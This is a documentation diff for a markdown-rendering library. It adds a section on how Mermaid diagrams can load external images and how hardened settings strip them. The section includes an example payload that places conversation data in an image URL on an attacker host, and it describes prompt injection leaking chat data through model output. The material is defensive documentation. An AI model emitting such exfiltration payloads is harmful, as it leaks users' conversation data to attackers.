@@ -242,6 +242,31 @@ export default function ChatMessage({ content, isAIGenerated }) {
 }
 ```
 
+## Mermaid Diagrams
+
+Fenced `mermaid` code blocks are not rendered by the rehype pipeline: [`@streamdown/mermaid`](/docs/plugins/mermaid) draws them in the browser, and Mermaid can load images from URLs inside a diagram (`<img>` in HTML labels, `A@{ img: "..." }` shapes, CSS in `themeCSS`) while it lays the diagram out, before anything is displayed.
+
+When a `rehype-harden` entry in `rehypePlugins` restricts URLs (anything stricter than the allow-all `defaultRehypePlugins.harden`), diagrams follow it too:
+
+- HTML labels are turned off, so tags in labels render as text. A diagram cannot turn them back on with `%%{init}%%` or frontmatter.
+- `A@{ img: "..." }` shapes whose URL fails `allowedImagePrefixes` are removed from the source before Mermaid renders it, and the node is drawn as a plain node.
+- Config and `style`/`classDef` statements that could request a URL (`url(...)`, `image-set`, `@import`, escapes) are removed.
+- The rendered SVG is checked again before it is displayed or downloaded: disallowed `img`/`image` elements are removed, and links that fail `allowedLinkPrefixes` become plain text.
+
+With the [prompt injection configuration](#protecting-against-prompt-injection) above, `A@{ img: "https://attacker.example/p?d=..." }` is dropped from the diagram and never requested.
+
+To render diagrams exactly as Mermaid produces them, for example when a Content Security Policy already restricts `img-src`, opt out:
+
+```tsx
+<Streamdown mermaid={{ unsecureRawMermaidRender: true }}>
+  {markdown}
+</Streamdown>
+```
+
+<Callout type="warn">
+  With `unsecureRawMermaidRender`, a diagram can load an image from any URL, which can leak conversation data to an attacker who can influence model output.
+</Callout>
+
 ## Custom HTML Tags
 
 By default, Streamdown's sanitizer strips unknown HTML tags (while preserving their content). If you need to render custom tags like `<ref>` or `<mention>`, use the `allowedTags` prop:
